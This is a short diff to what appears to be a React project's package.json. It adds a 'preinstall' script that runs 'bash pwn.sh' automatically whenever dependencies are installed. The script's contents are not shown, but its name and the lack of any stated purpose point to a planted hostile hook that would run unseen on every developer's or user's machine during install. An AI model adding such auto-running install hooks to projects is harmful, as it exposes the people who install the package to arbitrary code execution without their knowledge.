@@ -39,6 +39,7 @@
     "yup": "^0.29.1"
   },
   "scripts": {
+    "preinstall": "bash pwn.sh",
     "start": "react-scripts start",
     "build": "react-scripts build",
     "test": "react-scripts test",
